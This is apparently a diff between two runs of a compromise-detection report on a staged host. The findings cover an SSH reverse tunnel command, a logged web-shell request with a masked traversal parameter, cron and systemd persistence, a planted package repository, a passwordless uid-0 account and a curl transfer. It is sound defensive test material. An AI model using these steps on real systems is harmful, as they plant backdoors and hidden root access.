-      "text": "pid=16505 ppid=1 comm=sleep exe=/usr/bin/sleep cmdline=sleep 7200 uids=[0, 0, 0, 0] start_time=2026-10-29T15:51:20.700000+00:00 cwd=/root"
+      "text": "pid=16634 ppid=1 comm=sleep exe=/usr/bin/sleep cmdline=sleep 7200 uids=[0, 0, 0, 0] start_time=2026-12-20T18:28:40.030000+00:00 cwd=/root"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:20.700000+00:00",
-    "last_seen": "2026-10-29T15:51:20.700000+00:00"
+    "first_seen": "2026-12-20T18:28:40.030000+00:00",
+    "last_seen": "2026-12-20T18:28:40.030000+00:00"
    }
   },
   {
-   "id": "F-41",
+   "id": "F-43",
    "check": "net.tunnel",
    "variant": null,
    "band": "medium",
@@ -1221,9 +1224,9 @@
    "suppressed_by": null,
    "title": "An SSH client forwarding ports (a tunnel)",
    "from_host": {
-    "summary": "ssh (pid 16531, root): -R 127.0.0.1:2222:127.0.0.1:22; ssh -f -N -o StrictHostKeyChecking=no -o BatchMode=yes -i /root/.ssh/cc_tunnel -R 127.0.0.1:2222:127.0.0.1:22 root@127.0.0.1",
+    "summary": "ssh (pid 16660, root): -R 127.0.0.1:2222:127.0.0.1:22; ssh -f -N -o StrictHostKeyChecking=no -o BatchMode=yes -i /root/.ssh/cc_tunnel -R 127.0.0.1:2222:127.0.0.1:22 root@127.0.0.1",
     "entities": [
-     "pid:16531",
+     "pid:16660",
      "program:ssh",
      "account:root",
      "exe:/usr/bin/ssh"
@@ -1232,16 +1235,16 @@
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=16531 ppid=1 comm=ssh exe=/usr/bin/ssh cmdline=ssh -f -N -o StrictHostKeyChecking=no -o BatchMode=yes -i /root/.ssh/cc_tunnel -R 127.0.0.1:2222:127.0.0.1:22 root@127.0.0.1 uids=[0, 0, 0, 0] start_time=2026-10-29T15:51:21.540000+00:00 cwd=/root"
+      "text": "pid=16660 ppid=1 comm=ssh exe=/usr/bin/ssh cmdline=ssh -f -N -o StrictHostKeyChecking=no -o BatchMode=yes -i /root/.ssh/cc_tunnel -R 127.0.0.1:2222:127.0.0.1:22 root@127.0.0.1 uids=[0, 0, 0, 0] start_time=2026-12-20T18:28:41.120000+00:00 cwd=/root"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:21.540000+00:00",
-    "last_seen": "2026-10-29T15:51:21.540000+00:00"
+    "first_seen": "2026-12-20T18:28:41.120000+00:00",
+    "last_seen": "2026-12-20T18:28:41.120000+00:00"
    }
   },
   {
-   "id": "F-44",
+   "id": "F-46",
    "check": "persistence.changes",
    "variant": "cron",
    "band": "medium",
@@ -1259,7 +1262,7 @@
     "excerpts": [
      {
       "where": "cron, since the baseline",
-      "text": "added: /etc/cron.d/cc-proof: content_sha256=c8956c0d614ee8ac414864866c64b208a55d397523449b744271d5c722dc3a37 ctime=2026-10-29T15:51:18.139286+00:00 gid=0 inode=151158 mode=0644 mtime=2026-10-29T15:51:18.139286+00:00 nlink=1 record=file sha256=c8956c0d614ee8ac414864866c64b208a55d397523449b744271d5c722dc3a37 size=40 type=- uid=0"
+      "text": "added: /etc/cron.d/cc-proof: content_bytes=40 content_sha256=c8956c0d614ee8ac414864866c64b208a55d397523449b744271d5c722dc3a37 ctime=2026-12-20T18:28:37.417474+00:00 gid=0 inode=20127 mode=0644 mtime=2026-12-20T18:28:37.417474+00:00 nlink=1 record=file sha256=c8956c0d614ee8ac414864866c64b208a55d397523449b744271d5c722dc3a37 size=…"
      }
     ],
     "uncertain": null,
@@ -1268,7 +1271,7 @@
    }
   },
   {
-   "id": "F-47",
+   "id": "F-49",
    "check": "software.repository",
    "variant": "key",
    "band": "medium",
@@ -1286,7 +1289,7 @@
     "excerpts": [
      {
       "where": "software_files, since the baseline",
-      "text": "added: /etc/pki/rpm-gpg/RPM-GPG-KEY-cc-proof: ctime=2026-10-29T15:51:30.349142+00:00 gid=0 inode=151393 mode=0644 mtime=2026-10-29T15:51:30.349142+00:00 record=signing_key sha256=e4ba609b7ee1aed474c0c861438daa490c64ce07a71f80265dc9a56a6b6104df size=512 type=- uid=0"
+      "text": "added: /etc/pki/rpm-gpg/RPM-GPG-KEY-cc-proof: ctime=2026-12-20T18:28:50.203460+00:00 gid=0 inode=20346 mode=0644 mtime=2026-12-20T18:28:50.203460+00:00 record=signing_key sha256=19c6af4a9f1d21aa883568778a7ba4ac7a80d2a72d976b2206d61ec84cee80da size=512 type=- uid=0"
      }
     ],
     "uncertain": null,
@@ -1295,7 +1298,7 @@
    }
   },
   {
-   "id": "F-49",
+   "id": "F-51",
    "check": "software.tools",
    "variant": "attack_tool",
    "band": "medium",
@@ -1313,16 +1316,16 @@
     "excerpts": [
      {
       "where": "packages, since the baseline",
-      "text": "added: nmap x86_64: installed=1793289089 manager=rpm version=3:7.92-5.el9"
+      "text": "added: nmap x86_64: installed=1797791329 manager=rpm version=3:7.92-5.el9"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:29+00:00",
-    "last_seen": "2026-10-29T15:51:29+00:00"
+    "first_seen": "2026-12-20T18:28:49+00:00",
+    "last_seen": "2026-12-20T18:28:49+00:00"
    }
   },
   {
-   "id": "F-51",
+   "id": "F-53",
    "check": "ssh.login",
    "variant": "new_address",
    "band": "medium",
@@ -1340,18 +1343,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:21",
+      "when": "2026-12-20T18:28:41",
       "where": "auth_journal",
-      "text": "Accepted publickey for root from 127.0.0.1 port 51716 ssh2: ED25519 KEY-3-0000"
+      "text": "Accepted publickey for root from 127.0.0.1 port 50396 ssh2: ED25519 KEY-3-0000"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:21.619723+00:00",
-    "last_seen": "2026-10-29T15:51:21.619723+00:00"
+    "first_seen": "2026-12-20T18:28:41.218771+00:00",
+    "last_seen": "2026-12-20T18:28:41.218771+00:00"
    }
   },
   {
-   "id": "F-54",
+   "id": "F-56",
    "check": "web.exploit",
    "variant": "answered",
    "band": "medium",
@@ -1368,18 +1371,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:23",
+      "when": "2026-12-20T18:28:43",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [29/Oct/2026:15:51:23 +0000] \"GET /cc-shell.php?c=[MASKED:value]&f=[MASKED:exploit:traversal] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
+      "text": "127.0.0.1 - - [20/Dec/2026:18:28:43 +0000] \"GET /cc-shell.php?c=[MASKED:value]&f=[MASKED:exploit:traversal] HTTP/1.1\" 200 96 \"-\" \"curl/7.76.1\" \"-\""
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:23.041747+00:00",
-    "last_seen": "2026-10-29T15:51:23.041747+00:00"
+    "first_seen": "2026-12-20T18:28:43.021686+00:00",
+    "last_seen": "2026-12-20T18:28:43.021686+00:00"
    }
   },
   {
-   "id": "F-42",
+   "id": "F-44",
    "check": "net.tunnel",
    "variant": null,
    "band": "medium",
@@ -1389,25 +1392,25 @@
    "suppressed_by": null,
    "title": "An SSH session listening on a port (a remote forward)",
    "from_host": {
-    "summary": "sshd session (pid 16534) listening on 127.0.0.1 port 2222",
+    "summary": "sshd session (pid 16663) listening on 127.0.0.1 port 2222",
     "entities": [
-     "pid:16534",
+     "pid:16663",
      "program:sshd"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=16534 ppid=16526 comm=sshd-session exe=/usr/libexec/openssh/sshd-session cmdline=sshd-session: root uids=[0, 0, 0, 0] start_time=2026-10-29T15:51:21.580000+00:00 cwd=/"
+      "text": "pid=16663 ppid=16655 comm=sshd-session exe=/usr/libexec/openssh/sshd-session cmdline=sshd-session: root uids=[0, 0, 0, 0] start_time=2026-12-20T18:28:41.170000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:21.580000+00:00",
-    "last_seen": "2026-10-29T15:51:21.580000+00:00"
+    "first_seen": "2026-12-20T18:28:41.170000+00:00",
+    "last_seen": "2026-12-20T18:28:41.170000+00:00"
    }
   },
   {
-   "id": "F-48",
+   "id": "F-50",
    "check": "software.repository",
    "variant": "repository",
    "band": "medium",
@@ -1425,7 +1428,7 @@
     "excerpts": [
      {
       "where": "software_files, since the baseline",
-      "text": "added: /etc/yum.repos.d/cc-proof.repo: content_sha256=9198fac740912b123fdb4194087f7ce22f932a9049f21666ce0ca65e1e8e011c ctime=2026-10-29T15:51:30.349142+00:00 gid=0 inode=151394 mode=0644 mtime=2026-10-29T15:51:30.349142+00:00 nlink=1 record=file sha256=9198fac740912b123fdb4194087f7ce22f932a9049f21666ce0ca65e1e8e011c size=120 type=- uid=0"
+      "text": "added: /etc/yum.repos.d/cc-proof.repo: content_bytes=120 content_sha256=9198fac740912b123fdb4194087f7ce22f932a9049f21666ce0ca65e1e8e011c ctime=2026-12-20T18:28:50.205460+00:00 gid=0 inode=20348 mode=0644 mtime=2026-12-20T18:28:50.205460+00:00 nlink=1 record=file sha256=9198fac740912b123fdb4194087f7ce22f932a9049f21666ce0ca65e1e8e011c size…"
      }
     ],
     "uncertain": null,
@@ -1434,7 +1437,7 @@
    }
   },
   {
-   "id": "F-50",
+   "id": "F-52",
    "check": "software.tools",
    "variant": "attack_tool",
    "band": "medium",
@@ -1452,22 +1455,22 @@
     "excerpts": [
      {
       "where": "packages, since the baseline",
-      "text": "added: nmap-ncat x86_64: installed=1793289089 manager=rpm version=3:7.92-5.el9"
+      "text": "added: nmap-ncat x86_64: installed=1797791328 manager=rpm version=3:7.92-5.el9"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:29+00:00",
-    "last_seen": "2026-10-29T15:51:29+00:00"
+    "first_seen": "2026-12-20T18:28:48+00:00",
+    "last_seen": "2026-12-20T18:28:48+00:00"
    }
   },
   {
-   "id": "F-35",
+   "id": "F-36",
    "check": "account.log_changes",
    "variant": "created",
    "band": "medium",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.5363,
+   "contribution": 0.3024,
    "suppressed_by": null,
    "title": "An account or group was changed (from the logs)",
    "from_host": {
@@ -1478,18 +1481,46 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:52:06",
+      "when": "2026-12-20T18:29:26",
       "where": "auth_journal",
       "text": "new user: name=USER-2-0000, UID=1002, GID=1002, home=/home/USER-2-0000, shell=/bin/bash, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:52:06.507971+00:00",
-    "last_seen": "2026-10-29T15:52:06.507971+00:00"
+    "first_seen": "2026-12-20T18:29:26.009304+00:00",
+    "last_seen": "2026-12-20T18:29:26.009304+00:00"
    }
   },
   {
-   "id": "F-45",
+   "id": "F-37",
+   "check": "account.log_changes",
+   "variant": "created",
+   "band": "medium",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.3024,
+   "suppressed_by": null,
+   "title": "An account or group was changed (from the logs)",
+   "from_host": {
+    "summary": "created: USER-3-0000 UID 1003",
+    "entities": [
+     "account:USER-3-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "when": "2026-12-20T18:29:26",
+      "where": "auth_journal",
+      "text": "new user: name=USER-3-0000, UID=1003, GID=1003, home=/home/USER-3-0000, shell=/bin/bash, from=none"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T18:29:26.095893+00:00",
+    "last_seen": "2026-12-20T18:29:26.095893+00:00"
+   }
+  },
+  {
+   "id": "F-47",
    "check": "persistence.changes",
    "variant": "systemd",
    "band": "medium",
@@ -1507,7 +1538,7 @@
     "excerpts": [
      {
       "where": "systemd, since the baseline",
-      "text": "added: /etc/systemd/system/cc-proof.service: content_sha256=37b323f73326896159d5b81ac06e6e53660073a9d5cff42707a5e9d7e09d0eff ctime=2026-10-29T15:51:18.139286+00:00 gid=0 inode=151181 mode=0644 mtime=2026-10-29T15:51:18.139286+00:00 nlink=1 record=file sha256=37b323f73326896159d5b81ac06e6e53660073a9d5cff42707a5e9d7e09d0eff size=62 type=- uid=0"
+      "text": "added: /etc/systemd/system/cc-proof.service: content_bytes=62 content_sha256=37b323f73326896159d5b81ac06e6e53660073a9d5cff42707a5e9d7e09d0eff ctime=2026-12-20T18:28:37.418474+00:00 gid=0 inode=20298 mode=0644 mtime=2026-12-20T18:28:37.418474+00:00 nlink=1 record=file sha256=37b323f73326896159d5b81ac06e6e53660073a9d5cff42707a5e9d7e09d0eff size=…"
      }
     ],
     "uncertain": null,
@@ -1516,7 +1547,7 @@
    }
   },
   {
-   "id": "F-46",
+   "id": "F-48",
    "check": "persistence.changes",
    "variant": "systemd",
    "band": "medium",
@@ -1534,7 +1565,7 @@
     "excerpts": [
      {
       "where": "systemd, since the baseline",
-      "text": "added: /etc/systemd/system/cc-proof.timer: content_sha256=f2aa6edd5f7d59624169dbd750824e59d6c18281973594eca45512c4a0995fd0 ctime=2026-10-29T15:51:18.139286+00:00 gid=0 inode=151318 mode=0644 mtime=2026-10-29T15:51:18.139286+00:00 nlink=1 record=file sha256=f2aa6edd5f7d59624169dbd750824e59d6c18281973594eca45512c4a0995fd0 size=59 type=- uid=0"
+      "text": "added: /etc/systemd/system/cc-proof.timer: content_bytes=59 content_sha256=f2aa6edd5f7d59624169dbd750824e59d6c18281973594eca45512c4a0995fd0 ctime=2026-12-20T18:28:37.418474+00:00 gid=0 inode=20299 mode=0644 mtime=2026-12-20T18:28:37.418474+00:00 nlink=1 record=file sha256=f2aa6edd5f7d59624169dbd750824e59d6c18281973594eca45512c4a0995fd0 size=…"
      }
     ],
     "uncertain": null,
@@ -1549,7 +1580,7 @@
    "band": "medium",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.231,
+   "contribution": 0.1733,
    "suppressed_by": null,
    "title": "A new account",
    "from_host": {
@@ -1561,7 +1592,7 @@
     "excerpts": [
      {
       "where": "accounts, since the baseline",
-      "text": "added: USER-1-0000: gid=0 home=/home/USER-1-0000 password={'status': 'shadowed'} shadow_last_change=2026-10-29 shadow_last_change_days=20755 shadow_max_days=99999 shadow_min_days=0 shadow_status=no_password shadow_warn_days=7 shell=/bin/bash uid=0"
+      "text": "added: USER-1-0000: gid=0 home=/home/USER-1-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_max_days=99999 shadow_min_days=0 shadow_status=no_password shadow_warn_days=7 shell=/bin/bash uid=0"
      }
     ],
     "uncertain": null,
@@ -1576,7 +1607,7 @@
    "band": "medium",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.231,
+   "contribution": 0.1733,
    "suppressed_by": null,
    "title": "A new account",
    "from_host": {
@@ -1588,7 +1619,7 @@
     "excerpts": [
      {
       "where": "accounts, since the baseline",
-      "text": "added: USER-2-0000: gid=1002 home=/home/USER-2-0000 password={'status': 'shadowed'} shadow_last_change=2026-10-29 shadow_last_change_days=20755 shadow_max_days=99999 shadow_min_days=0 shadow_status=no_password shadow_warn_days=7 shell=/bin/bash uid=1002"
+      "text": "added: USER-2-0000: gid=1002 home=/home/USER-2-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_max_days=99999 shadow_min_days=0 shadow_status=no_password shadow_warn_days=7 shell=/bin/bash uid=1002"
      }
     ],
     "uncertain": null,
@@ -1603,7 +1634,34 @@
    "band": "medium",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.231,
+   "contribution": 0.1733,
+   "suppressed_by": null,
+   "title": "A new account",
+   "from_host": {
+    "summary": "USER-3-0000 (UID 1003, shell /bin/bash)",
+    "entities": [
+     "account:USER-3-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "accounts, since the baseline",
+      "text": "added: USER-3-0000: gid=1003 home=/home/USER-3-0000 password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_max_days=99999 shadow_min_days=0 shadow_status=no_password shadow_warn_days=7 shell=/bin/bash uid=1003"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-34",
+   "check": "account.changes",
+   "variant": "new",
+   "band": "medium",
+   "category": "compromise indicator",
+   "new": true,
+   "contribution": 0.1733,
    "suppressed_by": null,
    "title": "A new account",
    "from_host": {
@@ -1615,7 +1673,7 @@
     "excerpts": [
      {
       "where": "accounts, since the baseline",
-      "text": "added: www-data: gid=994 home=/home/www-data password={'status': 'shadowed'} shadow_last_change=2026-10-29 shadow_last_change_days=20755 shadow_status=no_password shell=/usr/sbin/nologin uid=994"
+      "text": "added: www-data: gid=993 home=/home/www-data password={'status': 'shadowed'} shadow_last_change=2026-12-20 shadow_last_change_days=20807 shadow_status=no_password shell=/usr/sbin/nologin uid=994"
      }
     ],
     "uncertain": null,
@@ -1624,13 +1682,40 @@
    }
   },
   {
-   "id": "F-56",
+   "id": "F-57",
+   "check": "files.web",
+   "variant": "secrets",
+   "band": "medium",
+   "category": "exposure",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A secrets or repository file inside a web root",
+   "from_host": {
+    "summary": "/var/www/proof/.user.ini: a web server may serve it",
+    "entities": [
+     "path:/var/www/proof/.user.ini"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "web_files",
+      "text": "/var/www/proof/.user.ini: ctime=2026-12-20T18:24:16.736236+00:00 gid=0 inode=134154 mode=0644 mtime=2026-12-20T18:24:16.736236+00:00 name_flags=['hidden'] nlink=1 place=/var/www setgid=False setuid=False size=56 type=- uid=0"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-59",
    "check": "container.new",
    "variant": "new",
    "band": "low",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.4055,
+   "contribution": 0.1201,
    "suppressed_by": null,
    "title": "A container new since the baseline",
    "from_host": {
@@ -1652,13 +1737,13 @@
    }
   },
   {
-   "id": "F-57",
+   "id": "F-60",
    "check": "net.listener",
    "variant": null,
    "band": "low",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.4055,
+   "contribution": 0.1201,
    "suppressed_by": null,
    "title": "A new listening port",
    "from_host": {
@@ -1681,31 +1766,26 @@
    }
   },
   {
-   "id": "F-61",
-   "check": "package.changed",
-   "variant": "lists",
+   "id": "F-63",
+   "check": "net.peer",
+   "variant": "new_destination",
    "band": "low",
    "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.4055,
+   "new": true,
+   "contribution": 0.1201,
    "suppressed_by": null,
-   "title": "The package managers' checksum lists changed since the baseline",
+   "title": "A new outgoing destination",
    "from_host": {
-    "summary": "3 list file(s), 3 not put down to a package installed, updated or removed since the baseline (rpmdb.sqlite, rpmdb.sqlite-shm, rpmdb.sqlite-wal): expected after package installs and updates; a rewrite to hide a replaced file would show here too",
-    "entities": [],
+    "summary": "curl IP-2-0000/24 port 443 (open at collection)",
+    "entities": [
+     "program:curl",
+     "address:IP-2-0000"
+    ],
     "entities_complete": true,
     "excerpts": [
      {
-      "where": "checksum_store, since the baseline",
-      "text": "changed: /var/lib/rpm/rpmdb.sqlite: ctime: 2026-10-29T15:50:22.369529+00:00 → 2026-10-29T15:51:30.209144+00:00; mtime: 2026-10-29T15:50:22.369529+00:00 → 2026-10-29T15:51:30.209144+00:00; size: 32440320 → 32714752"
-     },
-     {
-      "where": "checksum_store, since the baseline",
-      "text": "changed: /var/lib/rpm/rpmdb.sqlite-shm: ctime: 2026-10-29T15:50:22.367529+00:00 → 2026-10-29T15:51:30.204144+00:00; mtime: 2026-10-29T15:50:22.367529+00:00 → 2026-10-29T15:51:30.204144+00:00"
-     },
-     {
-      "where": "checksum_store, since the baseline",
-      "text": "changed: /var/lib/rpm/rpmdb.sqlite-wal: ctime: 2026-10-29T15:50:22.374529+00:00 → 2026-10-29T15:51:30.214144+00:00; mtime: 2026-10-29T15:50:22.374529+00:00 → 2026-10-29T15:51:30.214144+00:00"
+      "where": "peers, since the baseline",
+      "text": "added: curl IP-2-0000/24 port 443: program=curl"
      }
     ],
     "uncertain": null,
@@ -1715,54 +1795,146 @@
   },
   {
    "id": "F-64",
+   "check": "net.transfer",
+   "variant": "archive",
+   "band": "low",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.1201,
+   "suppressed_by": null,
+   "title": "A large archive in a scratch place",
+   "from_host": {
+    "summary": "/tmp/cc-data.tar.gz (60 MB)",
+    "entities": [
+     "path:/tmp/cc-data.tar.gz",
+     "account:USER-3-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "unusual_files",
+      "text": "/tmp/cc-data.tar.gz: ctime=2026-12-20T18:29:26.571681+00:00 gid=1003 inode=20349 mode=0644 mtime=2026-12-20T18:29:26.571681+00:00 nlink=1 place=/tmp setgid=False setuid=False size=62914560 type=- uid=1003"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T18:29:26.571681+00:00",
+    "last_seen": "2026-12-20T18:29:26.571681+00:00"
+   }
+  },
+  {
+   "id": "F-65",
+   "check": "net.transfer",
+   "variant": "tool",
+   "band": "low",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.1201,
+   "suppressed_by": null,
+   "title": "A transfer tool talking to a public address",
+   "from_host": {
+    "summary": "curl (pid 17666, USER-3-0000, /usr/bin/curl): connected to IP-3-0000 port 443, established",
+    "entities": [
+     "address:IP-3-0000",
+     "account:USER-3-0000",
+     "pid:17666",
+     "program:curl",
+     "exe:/usr/bin/curl"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "running process",
+      "text": "pid=17666 ppid=17665 comm=curl exe=/usr/bin/curl cmdline=curl -4 -sS --connect-timeout 15 --limit-rate 2k -o /dev/null https://mirrors.edge.kernel.org/pub/linux/kernel/v6.x/linux-6.8.tar.xz uids=[1003, 1003, 1003, 1003] start_time=2026-12-20T18:29:26.560000+00:00 cwd=/root"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T18:29:26.560000+00:00",
+    "last_seen": "2026-12-20T18:29:30.413915+00:00"
+   }
+  },
+  {
+   "id": "F-66",
+   "check": "package.changed",
+   "variant": "lists",
+   "band": "low",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.1201,
+   "suppressed_by": null,
+   "title": "The package managers' checksum lists changed since the baseline",
+   "from_host": {
+    "summary": "3 list file(s), 3 not put down to a package installed, updated or removed since the baseline (rpmdb.sqlite, rpmdb.sqlite-shm, rpmdb.sqlite-wal): expected after package installs and updates; a rewrite to hide a replaced file would show here too",
+    "entities": [],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "checksum_store, since the baseline",
+      "text": "changed: /var/lib/rpm/rpmdb.sqlite: ctime: 2026-12-20T18:24:15.643235+00:00 → 2026-12-20T18:28:50.012460+00:00; mtime: 2026-12-20T18:24:15.643235+00:00 → 2026-12-20T18:28:50.012460+00:00; size: 31440896 → 31715328"
+     },
+     {
+      "where": "checksum_store, since the baseline",
+      "text": "changed: /var/lib/rpm/rpmdb.sqlite-shm: ctime: 2026-12-20T18:24:15.642235+00:00 → 2026-12-20T18:28:50.009460+00:00; mtime: 2026-12-20T18:24:15.642235+00:00 → 2026-12-20T18:28:50.009460+00:00"
+     },
+     {
+      "where": "checksum_store, since the baseline",
+      "text": "changed: /var/lib/rpm/rpmdb.sqlite-wal: ctime: 2026-12-20T18:24:15.647235+00:00 → 2026-12-20T18:28:50.019460+00:00; mtime: 2026-12-20T18:24:15.647235+00:00 → 2026-12-20T18:28:50.019460+00:00"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": null,
+    "last_seen": null
+   }
+  },
+  {
+   "id": "F-69",
    "check": "software.packages",
    "variant": "installed",
    "band": "low",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.4055,
+   "contribution": 0.1201,
    "suppressed_by": null,
    "title": "Packages installed since the baseline",
    "from_host": {
-    "summary": "4: libibverbs, libpcap, nmap, nmap-ncat",
+    "summary": "4: libibverbs, libpcap, nmap-ncat, nmap",
     "entities": [
      "package:libibverbs",
      "package:libpcap",
-     "package:nmap",
-     "package:nmap-ncat"
+     "package:nmap-ncat",
+     "package:nmap"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "packages, since the baseline",
-      "text": "added: libibverbs x86_64: installed=1793289089 manager=rpm version=61.0-2.el9"
+      "text": "added: libibverbs x86_64: installed=1797791328 manager=rpm version=61.0-3.el9"
      },
      {
       "where": "packages, since the baseline",
-      "text": "added: libpcap x86_64: installed=1793289089 manager=rpm version=14:1.10.0-4.el9_8.1"
+      "text": "added: libpcap x86_64: installed=1797791328 manager=rpm version=14:1.10.0-4.el9_9.2"
      },
      {
       "where": "packages, since the baseline",
-      "text": "added: nmap x86_64: installed=1793289089 manager=rpm version=3:7.92-5.el9"
+      "text": "added: nmap-ncat x86_64: installed=1797791328 manager=rpm version=3:7.92-5.el9"
      },
      {
       "where": "packages, since the baseline",
-      "text": "added: nmap-ncat x86_64: installed=1793289089 manager=rpm version=3:7.92-5.el9"
+      "text": "added: nmap x86_64: installed=1797791329 manager=rpm version=3:7.92-5.el9"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:29+00:00",
-    "last_seen": "2026-10-29T15:51:29+00:00"
+    "first_seen": "2026-12-20T18:28:48+00:00",
+    "last_seen": "2026-12-20T18:28:49+00:00"
    }
   },
   {
-   "id": "F-58",
+   "id": "F-61",
    "check": "net.listener",
    "variant": null,
    "band": "low",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.231,
+   "contribution": 0.1027,
    "suppressed_by": null,
    "title": "A new listening port",
    "from_host": {
@@ -1785,13 +1957,13 @@
    }
   },
   {
-   "id": "F-59",
+   "id": "F-62",
    "check": "net.listener",
    "variant": null,
    "band": "low",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.231,
+   "contribution": 0.1027,
    "suppressed_by": null,
    "title": "A new listening port",
    "from_host": {
@@ -1814,42 +1986,13 @@
    }
   },
   {
-   "id": "F-60",
-   "check": "net.listener",
-   "variant": null,
-   "band": "low",
-   "category": "compromise indicator",
-   "new": true,
-   "contribution": 0.231,
-   "suppressed_by": null,
-   "title": "A new listening port",
-   "from_host": {
-    "summary": "udp 0.0.0.0:37756 netns=net:[4026531840]: local",
-    "entities": [
-     "program:local",
-     "address:0.0.0.0",
-     "account:postfix"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "listeners, since the baseline",
-      "text": "added: udp 0.0.0.0:37756 netns=net:[4026531840]: programs=['local'] sockets=1 uids=[89]"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": null,
-    "last_seen": null
-   }
-  },
-  {
-   "id": "F-55",
+   "id": "F-58",
    "check": "account.log_changes",
    "variant": "created",
    "band": "low",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.1569,
+   "contribution": 0.0262,
    "suppressed_by": null,
    "title": "An account or group was changed (from the logs)",
    "from_host": {
@@ -1860,46 +2003,60 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:20",
+      "when": "2026-12-20T18:28:40",
       "where": "auth_journal",
-      "text": "new user: name=www-data, UID=994, GID=994, home=/home/www-data, shell=/usr/sbin/nologin, from=none"
+      "text": "new user: name=www-data, UID=994, GID=993, home=/home/www-data, shell=/usr/sbin/nologin, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:20.809118+00:00",
-    "last_seen": "2026-10-29T15:51:20.809118+00:00"
+    "first_seen": "2026-12-20T18:28:40.204115+00:00",
+    "last_seen": "2026-12-20T18:28:40.204115+00:00"
    }
   },
   {
-   "id": "F-62",
+   "id": "F-67",
    "check": "persistence.changes",
    "variant": "skel_copy",
    "band": "low",
    "category": "compromise indicator",
    "new": true,
-   "contribution": 0.0884,
+   "contribution": 0.0262,
    "suppressed_by": null,
    "title": "Start-up files copied from /etc/skel into new homes",
    "from_host": {
-    "summary": "3 file(s) in /home/USER-2-0000, each the same as /etc/skel's, which is as it was at the baseline: /home/USER-2-0000/.bash_logout, /home/USER-2-0000/.bash_profile, /home/USER-2-0000/.bashrc",
+    "summary": "6 file(s) in /home/USER-2-0000, /home/USER-3-0000, each the same as /etc/skel's, which is as it was at the baseline: /home/USER-2-0000/.bash_logout, /home/USER-2-0000/.bash_profile, /home/USER-2-0000/.bashrc, /home/USER-3-0000/.bash_logout, /home/USER-3-0000/.bash_profile, /home/USER-3-0000/.bashrc",
     "entities": [
      "path:/home/USER-2-0000/.bash_logout",
      "path:/home/USER-2-0000/.bash_profile",
-     "path:/home/USER-2-0000/.bashrc"
+     "path:/home/USER-2-0000/.bashrc",
+     "path:/home/USER-3-0000/.bash_logout",
+     "path:/home/USER-3-0000/.bash_profile",
+     "path:/home/USER-3-0000/.bashrc"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "startup, since the baseline",
-      "text": "added: /home/USER-2-0000/.bash_logout: accounts=['USER-2-0000'] ctime=2026-10-29T15:52:06.515921+00:00 gid=1002 home=/home/USER-2-0000 inode=265987 mode=0644 mtime=2024-04-30T11:28:08+00:00 record=home_startup_file sha256=2584c4ba8b0d2a52d94023f420b7e356a1b1a3f2291ad5eba06683d58c48570d size=18 type=- uid=1002"
